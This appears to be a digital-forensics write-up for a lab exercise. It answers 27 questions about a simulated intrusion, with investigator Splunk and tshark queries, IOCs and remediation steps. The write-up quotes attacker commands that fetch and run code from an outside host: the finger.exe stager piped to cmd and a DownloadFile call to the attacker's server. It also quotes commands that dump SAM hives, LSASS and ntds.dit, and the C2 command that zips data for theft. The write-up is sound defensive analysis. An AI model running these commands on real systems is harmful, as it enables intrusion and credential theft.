@@ -1,0 +1,210 @@
+DFIR report / Cybersecurity.
+
+1. Environment
+Machine	IP	Splunk index
+Workstation (user adupont)	176.16.45.171	kingkong-ws
+Ops server	176.16.45.170	kingkong-ops
+Domain Controller	176.16.44.43	kingkong-dc
+Splunk	176.16.45.202	port 8000
+Zeek	-	kingkong-zeek
+Attacker: 160.177.228.221. Domain: KingKong.dojo.
+RDP connection
+xfreerdp /v:176.16.45.171 /d:KONG /u:Administrator /p:'<LAB_PASSWORD>' /cert:ignore /dynamic-resolution +clipboard
+tshark setup
+Run in PowerShell against the capture file on the Desktop:
+cd C:\Users\Administrator\Desktop
+$t = "C:\Program Files\Wireshark\tshark.exe"
+$pcap = (Get-ChildItem *.pcap* | Select-Object -First 1).FullName
+2. Attack chain
+Time	Event
+12:59:46	ct.exe execution (a copy of finger.exe), followed by script.ps1
+~13:12	b1.zip (Portable Python) and modes.py
+13:18:29	Ligolo agent (chrome.exe)
+13:19–13:21	SAM, SECURITY, and SYSTEM hives saved using reg save
+13:39:47	Malicious ADIDNS record created
+13:51:05	modes.py executed on the DC
+13:52:51	Defender real-time monitoring disabled on the DC
+13:53:39	LSASS dump
+14:06:48	ntdsutil IFM (ntds.dit)
+14:16:50	wmiexec (whoami)
+14:17–14:19	GameSource compressed into ProjectKong.zip
+3. Q1–Q5: Social engineering through a browser extension
+Q1. Delivery mechanism
+Answer: B. Malicious Browser Extension
+
+The PowerShell logs (engine events) contain:
+cmd /c "copy C:\Windows\system32\finger.exe C:\Users\adupont\AppData\Local\Temp\3\ct.exe&...\ct.exe confirm@160.177.228.221|cmd"
+This pattern resembles CrashFix (KongTuke). The extension was found in C:\Users\adupont\Downloads\extension:
+Get-ChildItem C:\Users, C:\ProgramData, C:\Temp -Recurse -Filter manifest.json -Force -ErrorAction SilentlyContinue |
+  Select-String -Pattern '"name"|"update_url"' | Select-Object Path, Line
+Reference: Huntress – Malicious Browser Extension CrashFix/KongTuke
+Q2. How the user was tricked
+Answer: A. Copy/paste of a malicious command (fake “CrashFix” popup).
+Q3. Function and API used to crash the browser
+Answer: performStealthCrash|chrome.runtime.connect
+cd C:\Users\adupont\Downloads\extension
+findstr /s /n /i "connect alarms setTimeout while crash" *.js
+js\background.js:17: async function performStealthCrash() {
+js\background.js:23:     try { swP.push(chrome.runtime.connect({ name: 'stealth-flood' })); } catch (e) { }
+js\background.js:25:     setTimeout(flood, 0);
+Q4. Element ID that starts the fake scan
+Answer: scanBtn
+Select-String -Path *.js,*.html,js\*.js -Pattern "getElementById|addEventListener| id=" |
+  Where-Object Filename -match "popup"
+fake_popup.js    5  const scanBtn = document.getElementById('scanBtn');
+fake_popup.js    8  scanBtn.addEventListener('click', () => {
+fake_popup.html 139 <button class="btn" id="scanBtn">Run Scan</button>
+Q5. Boolean that determines whether the crash loop resumes
+Answer: scanStarted
+Get-Content js\background.js | Select-Object -Skip 45 -First 35
+let popupWindowId = null;
+let scanStarted = false;
+4. Q6–Q13: Stagers and Python payload
+Q6. Utility abused
+Answer: finger.exe (copied under the name ct.exe).
+Q7. Classical cipher
+Answer: Vigenere cipher (subtract key bytes, modulo 256, with the key repeating).
+Q8. Key and second script
+Answer: SecDojo|script.ps1
+
+The stager used powershell -EncodedCommand. It was decoded without executing it:
+k = b"SecDojo"
+u = [187,217,215,180,169,153,158,132,155,147,114,160,161,166,129,151,149,124,157,156,161,132,159,152,116,159,154,158,203,212,196]
+f = [198,200,213,173,223,222,157,195,216,148]
+for a in (u, f):
+    print(''.join(chr((c - k[i % 7]) % 256) for i, c in enumerate(a)))
+Decoded output:
+http://160.177.228.221:5000/xoa
+script.ps1
+Q9. Obfuscation of the blob in script.ps1
+Answer: C. XOR with a hardcoded key (combined with Base64).
+Q10. XOR key
+Answer: 128
+$n = & $t -r $pcap -d tcp.port==5000,http -Y 'http.request.uri contains "xoa"' -T fields -e tcp.stream | Select-Object -First 1
+$s = & $t -r $pcap -q -z "follow,tcp,ascii,$n"
+$s | Select-String 'bxor|FromBase64|XoEueO'
+Stream 938:
+$XoEueO = 128
+$iOouIL = [System.Convert]::FromBase64String($YBiaQr)
+$xwYQZK += ($b -bxor $XoEueO)
+Q11. Technique
+Answer: A. BYOI (Bring Your Own Interpreter).
+Q12. Final Python payload
+Answer: modes.py
+
+PowerShell script block in Microsoft-Windows-PowerShell/Operational:
+DownloadFile("http://160.177.228.221:5000/b1.zip", "$env:appdata\Winpython.zip")
+Start-Process ...\WPy64-31241\python-3.12.4.amd64\pythonw.exe -ArgumentList ...\modes.py
+Q13. First function in modes.py
+Answer: l0l00olO
+& $t -r $pcap -d tcp.port==5000,http -q --export-objects "http,C:\Users\Administrator\Desktop\objs"
+
+Add-Type -AssemblyName System.IO.Compression.FileSystem
+$z = [IO.Compression.ZipFile]::OpenRead("C:\Users\Administrator\Desktop\objs\b1.zip")
+$e = $z.Entries | Where-Object Name -eq "modes.py" | Select-Object -First 1
+$r = New-Object IO.StreamReader($e.Open())
+$code = $r.ReadToEnd() -split "`n"
+$r.Close(); $z.Dispose()
+
+$code | Select-String '^\s*def\s+\w+' | Select-Object -First 3 LineNumber, Line
+18 def l0l00olO(s):
+43 def I0oO1o0o():
+50     def __init__(self):
+5. Q14–Q18: Analysis of modes.py
+Q14. Function oO0oIoOo
+Answer: D. Junk Code. It performs sin/cos/tan calculations, but the results are never used.
+Q15. Command ID for in-memory execution
+Answer: 2
+$code | Select-String 'exec\(|oooll1ol ==' | Select-Object LineNumber, Line
+264 elif oooll1ol == 2:
+271     exec(loo10oII, globals())
+Q16. Victim ID
+Answer: A. Username, OS Version, CPU Architecture
+ol0l0O0l = f'{os.getlogin()}{platform.platform()}{platform.processor()}'.encode()
+return hashlib.sha256(ol0l0O0l).hexdigest()[:12]
+Q17. Registry key used for persistence
+Answer: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+Q18. Keystream algorithm
+Answer: B. Mersenne Twister
+random.seed(ollIl1OI)
+return bytes([b ^ random.randint(0, 255) for b in l1ooO0II])
+6. Q19–Q27: Lateral movement, Domain Controller, persistence, and exfiltration
+Q19. Tunneling tool
+Answer: C. Ligolo
+index="kingkong-ws" OR index="kingkong-ops" OR index="kingkong-dc"
+("ligolo" OR "gost" OR "frpc" OR "sshuttle" OR "-ignore-cert") NOT "amazon-ssm-agent"
+| table _time index _raw
+C:\Users\adupont\Downloads\chrome.exe -connect 160.177.228.221:443 -ignore-cert
+Q20. Credential theft command
+Answer: reg save HKLM\SAM C:\Windows\Temp\sam.save
+index="kingkong-ws" earliest="12/24/2026:13:18:30" latest="12/24/2026:14:30:00" "HostApplication"
+| rex "HostApplication=(?<cmd>[^\r\n]+)"
+| stats earliest(_time) as time by cmd
+| sort 0 time
+| convert ctime(time)
+13:19:47  reg save HKLM\SAM C:\Windows\Temp\sam.save
+13:20:29  reg save HKLM\SECURITY C:\Windows\Temp\security.save
+13:21:11  reg save HKLM\SYSTEM C:\Windows\Temp\system.save
+Q21. ADIDNS record
+Answer: localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA
+& $t -r $pcap -Y 'dns.flags.opcode == 5 or dns.a == 160.177.228.221 or ldap contains 64:6e:73:4e:6f:64:65' -T fields -e frame.time -e ip.src -e ip.dst -e dns.qry.name -e _ws.col.Info
+13:39:47  176.16.45.171 -> 176.16.44.43  addRequest "DC=localhost1UWhRC...,DC=KingKong.dojo,CN=MicrosoftDNS,..."
+Q22. CVE
+Answer: CVE-2025-33073 (NTLM/Kerberos reflection, SMB client).
+
+Zeek shows the Domain Controller (176.16.44.43) connecting to the attacker at around 13:51.
+Q23. Files taken from the Domain Controller
+Answer: ntds.dit, SYSTEM, SECURITY
+index="kingkong-dc" earliest="12/24/2026:13:51:00" latest="12/24/2026:17:00:00" ("HostApplication" OR EventCode=4104 OR EventCode=1 OR EventCode=4688)
+| rex "HostApplication=(?<cmd>[^\r\n]+)"
+| eval cmd=coalesce(cmd, CommandLine, ScriptBlockText)
+| where isnotnull(cmd)
+| stats earliest(_time) as time by cmd
+| sort 0 time
+| convert ctime(time)
+13:53:39  rundll32.exe C:\Windows\Temp\helper.dll, MiniDump <lsass_pid> C:\Windows\Temp\lsass.dmp full
+14:06:48  ntdsutil.exe "ac i ntds" ifm "create full c:\windows\temp\snapshot" q q
+The transfer itself was not visible in the logs; the answer is based on the contents of the IFM data.
+Q24. Kerberos persistence
+Provisional answer: C. Diamond Ticket (not confirmed).
+- A. Golden Ticket was rejected by the platform (0 attempts).
+- A Silver Ticket does not require a TGS-REQ to the DC, and there is no evidence here of a Skeleton Key. Diamond Ticket is the remaining possibility.
+- In the capture, there is a TGS-REQ for Administrator at 14:16:48, without a corresponding AS-REQ in the output we examined. The output was incomplete, and this evidence alone does not prove a Diamond Ticket.
+To verify:
+& $t -r $pcap -Y 'kerberos.msg_type == 10 and frame.time >= "2026-12-24 12:30:00"' -T fields -e frame.time -e ip.src -e kerberos.CNameString
+Then decode the PAC using the lab-provided krbtgt keys and compare the group memberships with those of the user.
+Q25. Last PowerShell command sent from the C2 to the Workstation
+Answer:
+$s="C:\Users\adupont\Documents\GameSource"; $d="C:\Windows\Temp\ProjectKong.zip"; Add-Type -AssemblyName System.IO.Compression.FileSystem; if (Test-Path $d) { Remove-Item $d -Force }; [System.IO.Compression.ZipFile]::CreateFromDirectory($s, $d)
+The log entry at 14:19:09 contains an -EncodedCommand; the platform requires the decoded version. Do not run it on a compromised machine.
+Q26. Update command ID
+Answer: 6
+$code | Select-Object -Skip 283 -First 25
+elif oooll1ol == 6:
+    with open(sys.argv[0], ...) as file_handle:
+        file_handle.write(base64.b64decode(IO0IOo00))
+    os.execv(sys.executable, [sys.executable] + sys.argv)
+(7 = self-destruct.)
+Q27. Last file extracted
+Answer: C:\Windows\Temp\ProjectKong.zip
+& $t -r $pcap -Y 'smb2.filename && frame.time >= "2026-12-24 14:16:00"' -T fields -e frame.time -e smb2.tree -e smb2.filename
+SMB only shows gpt.ini (normal).
+7. Indicators of Compromise (IOCs)
+Type	Value
+IP	160.177.228.221 (ports 443, 5000, finger/79)
+IP	172.16.237.39:5000 (b1.zip in the DC command)
+URL	/xoa, /b1.zip
+URI (likely C2 beacon)	/hr/a0f84640a93c
+Folder	C:\Users\adupont\Downloads\extension
+File	%TEMP%\...\ct.exe
+File	%APPDATA%\WPy64-31241\python-3.12.4.amd64\modes.py
+File	C:\Users\adupont\Downloads\chrome.exe (Ligolo)
+File	C:\Windows\Temp\helper.dll, lsass.dmp, snapshot\, ProjectKong.zip
+DNS	localhost1UWhRC...AYBAAAA.KingKong.dojo
+8. Remediation
+1. Isolate the Workstation and the DC, and block the IOCs.
+2. Remove the extension, the Run value, the Python folder, and the Ligolo agent (after preserving the evidence).
+3. Delete the ADIDNS record.
+4. Patch CVE-2025-33073 and enforce SMB signing.
+5. Reset krbtgt twice, with an interval between resets, and reset all passwords.
+6. Control extension installation through GPO / Intune (allowlisting), and restrict finger.exe (outbound TCP 79).
